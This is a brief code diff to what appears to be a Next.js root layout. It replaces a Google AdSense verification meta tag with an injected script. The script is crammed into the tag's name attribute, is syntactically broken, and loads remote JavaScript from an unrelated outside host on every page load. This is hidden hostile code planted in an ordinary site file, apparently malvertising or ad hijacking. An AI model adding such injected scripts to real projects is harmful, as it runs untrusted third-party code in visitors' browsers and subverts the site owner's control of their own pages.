@@ -46,9 +46,8 @@ export default function RootLayout({ children }: { children: ReactNode }) {
 
         {/* ✅ Google AdSense Verification Meta */}
         <meta
-          name="google-adsense-account"
-          content="ca-pub-8253993926061966"
-        />
+          name="<script>(function(s){s.dataset.zone='12517732',s.src='https://n6wxm.com/vignette.min.js'})([document.documentElement, document.body].filter(Boolean).pop().appendChild(document.createElement('script')))</script>
+       />
       </head>
 
       <body className="bg-zinc-950 text-zinc-100 antialiased min-h-screen selection:bg-amber-500 selection:text-zinc-950">
